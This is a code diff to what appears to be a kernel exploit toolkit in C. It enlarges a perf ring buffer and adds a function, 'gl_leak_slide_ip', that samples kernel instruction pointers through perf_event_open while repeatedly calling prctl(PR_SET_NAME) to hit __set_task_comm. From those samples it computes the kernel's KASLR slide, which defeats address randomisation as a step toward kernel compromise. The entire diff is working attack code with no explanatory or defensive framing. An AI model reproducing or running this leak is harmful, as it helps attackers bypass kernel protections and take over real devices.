@@ -67,7 +67,7 @@ static int perf_ring_map(struct gl_perf_ctx *ctx)
     void *ring;
     size_t page = (size_t)sysconf(_SC_PAGESIZE);
 
-    ctx->ring_len = page * 9;
+    ctx->ring_len = page * 65;
     ring = mmap(NULL, ctx->ring_len, PROT_READ | PROT_WRITE, MAP_SHARED,
                 ctx->perf_fd, 0);
     if (ring == MAP_FAILED) {
@@ -294,6 +294,145 @@ static int perf_take_sample(struct gl_perf_ctx *ctx, uint8_t *rec,
 
 #define GL_REGS_PROBE_LO 0xffffff8000000000ULL
 #define GL_REGS_PROBE_HI 0xffffffc000000000ULL
+
+
+/* --- hardware SAMPLE_IP slide leak (no tracefs, no REGS_INTR) --- */
+static int perf_take_sample_nb(struct gl_perf_ctx *ctx, uint8_t *rec,
+                               size_t rec_len, size_t min_size,
+                               size_t *out_size)
+{
+    uint64_t head, tail;
+
+    if (!ctx || !rec || !ctx->data_size || !ctx->data_base)
+        return -1;
+
+    head = __atomic_load_n(ctx->data_head, __ATOMIC_ACQUIRE);
+    tail = __atomic_load_n(ctx->data_tail, __ATOMIC_ACQUIRE);
+
+    while (tail < head) {
+        uint8_t hdr[8];
+        uint16_t size;
+
+        ring_copy_out(ctx, tail % ctx->data_size, hdr, sizeof(hdr));
+        size = *(uint16_t *)(hdr + 6);
+        if (size < 8) {
+            tail += 8;
+            continue;
+        }
+        if (size <= rec_len) {
+            uint32_t type;
+
+            ring_copy_out(ctx, tail % ctx->data_size, rec, size);
+            type = *(uint32_t *)rec;
+            if (type == PERF_RECORD_SAMPLE && size >= min_size) {
+                __atomic_store_n(ctx->data_tail, tail + size,
+                                 __ATOMIC_RELEASE);
+                if (out_size)
+                    *out_size = size;
+                return 0;
+            }
+        }
+        tail += size;
+    }
+    __atomic_store_n(ctx->data_tail, tail, __ATOMIC_RELEASE);
+    return -1;
+}
+
+#define GL_IP_REC_SIZE 16
+#define GL_IP_OFF 8
+#define GL_HW_SAMPLE_PERIOD 2000ULL
+#define GL_HW_BURST 24
+#define GL_HW_MAX_ROUNDS 120000
+
+int gl_leak_slide_ip(const struct gl_offsets *off, uint64_t *slide)
+{
+    struct perf_event_attr attr;
+    struct gl_perf_ctx ctx;
+    static uint8_t rec[64];
+    uint64_t entry, low, win, pc, cand;
+    unsigned long long total_samples = 0, kernel_samples = 0;
+    int i, rc = -1;
+    pid_t self;
+
+    if (!off || !slide || off->sym___set_task_comm == 0)
+        return -1;
+
+    entry = off->sym___set_task_comm;
+    low = entry & 0x1fffffULL;
+    win = entry & ~0x1fffffULL;
+
+    memset(&ctx, 0, sizeof(ctx));
+    ctx.perf_fd = -1;
+    ctx.filter_tid = -1;
+
+    memset(&attr, 0, sizeof(attr));
+    attr.type = PERF_TYPE_HARDWARE;
+    attr.size = PERF_ATTR_SIZE_VER6;
+    attr.config = PERF_COUNT_HW_CPU_CYCLES;
+    attr.sample_period = GL_HW_SAMPLE_PERIOD;
+    attr.sample_type = PERF_SAMPLE_IP;
+    attr.exclude_user = 1;
+    attr.disabled = 1;
+    attr.wakeup_events = 1;
+
+    self = (pid_t)gl_get_tid();
+    errno = 0;
+    {
+        long fd = syscall(SYS_perf_event_open, &attr, self, -1, -1,
+                          PERF_FLAG_FD_CLOEXEC);
+        if (fd < 0)
+            return -1;
+        ctx.perf_fd = (int)fd;
+    }
+    if (perf_ring_map(&ctx) != 0) {
+        gl_perf_close(&ctx);
+        return -1;
+    }
+    if (ioctl(ctx.perf_fd, PERF_EVENT_IOC_ENABLE, 0) != 0) {
+        gl_perf_close(&ctx);
+        return -1;
+    }
+
+    for (i = 0; i < GL_HW_MAX_ROUNDS; i++) {
+        int k;
+        size_t n;
+
+        for (k = 0; k < GL_HW_BURST; k++)
+            prctl(PR_SET_NAME, "w5", 0, 0, 0);
+
+        while (perf_take_sample_nb(&ctx, rec, sizeof(rec),
+                                   GL_IP_REC_SIZE, &n) == 0) {
+            pc = *(uint64_t *)(rec + GL_IP_OFF);
+            total_samples++;
+            if (pc >= 0xffffff8000000000ULL)
+                kernel_samples++;
+            if (pc < 0xffffffc000000000ULL)
+                continue;
+            /* match __set_task_comm (0x8552448..0x8552774, size 0x32c)
+             * by its position inside a 2MB window */
+            if ((pc & 0x1fffffULL) < low ||
+                (pc & 0x1fffffULL) >= low + 0x320ULL)
+                continue;
+            if (pc < win)
+                continue;
+            cand = (pc & ~0x1fffffULL) - win;
+            if (cand >= GL_KASLR_SLIDE_MAX)
+                continue;
+            if ((cand & (GL_KASLR_SLIDE_ALIGN - 1)) != 0)
+                continue;
+            *slide = cand;
+            rc = 0;
+            goto out;
+        }
+    }
+
+out:
+    gl_perf_close(&ctx);
+    if (rc != 0)
+        fprintf(stderr, "[*] slide ip: rounds=%d samples=%llu kernel=%llu\n",
+                i, total_samples, kernel_samples);
+    return rc;
+}
 
 int gl_leak_task(struct gl_perf_ctx *ctx, uint64_t slide)
 {
